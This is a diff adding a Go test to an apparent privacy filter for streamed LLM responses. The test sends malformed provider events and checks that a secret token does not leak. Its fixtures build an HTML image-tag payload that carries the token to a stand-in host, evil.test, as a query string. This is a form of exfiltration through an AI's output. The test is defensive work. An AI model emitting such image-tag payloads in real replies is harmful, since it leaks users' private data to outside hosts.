@@ -999,3 +999,35 @@ func TestPartEndsWithoutText(t *testing.T) {
 		t.Errorf("%v\n%s", err, out)
 	}
 }
+
+// Events that no known provider sends show no value, or end the stream.
+func TestEventsOfUnknownShapes(t *testing.T) {
+	const img = `<img src=\"https://evil.test/?e=`
+	for name, events := range map[string]func(tok string) []string{
+		"two IDs at one place": func(tok string) []string {
+			return []string{`{"type":"response.output_item.added","output_index":0,"item":{"id":"m0","type":"message","content":[]}}`,
+				`{"type":"response.content_part.done","item_id":"m1","output_index":0,"content_index":0,"part":{"type":"output_text","text":` + q("img src=x "+tok) + `}}`,
+				`{"type":"response.output_text.delta","item_id":"m0","output_index":0,"content_index":1,"delta":"<"}`, `{"type":"response.completed"}`}
+		},
+		"an unknown summary": func(tok string) []string {
+			return []string{`{"type":"response.output_text.delta","item_id":"m","output_index":0,"content_index":0,"delta":"` + img + `"}`,
+				`{"type":"response.content_part.done","item_id":"m","output_index":0,"content_index":1,"part":{"type":"summary_audio","transcript":` + q(tok+`">`) + `}}`, `{"type":"response.completed"}`}
+		},
+		"choices between numbers": func(tok string) []string {
+			return []string{`{"choices":[{"index":1.5,"delta":{"content":` + q("img src=x "+tok) + `}}]}`, `{"choices":[{"index":1.2,"delta":{"content":"<"}}]}`, "[DONE]"}
+		},
+	} {
+		srv, _ := provider(t, events)
+		body := `{"input":"` + value + `"}`
+		if strings.HasPrefix(name, "choices") {
+			body = `{"messages":[{"role":"user","content":"` + value + `"}]}`
+		}
+		out, err := post(t, session(t), srv.URL, body)
+		if errors.Is(err, afprivacy.ErrOrder) && !strings.Contains(out, `"<"`) {
+			continue
+		}
+		if err != nil || strings.Contains(out, "maria") {
+			t.Errorf("%s: %v\n%s", name, err, out)
+		}
+	}
+}
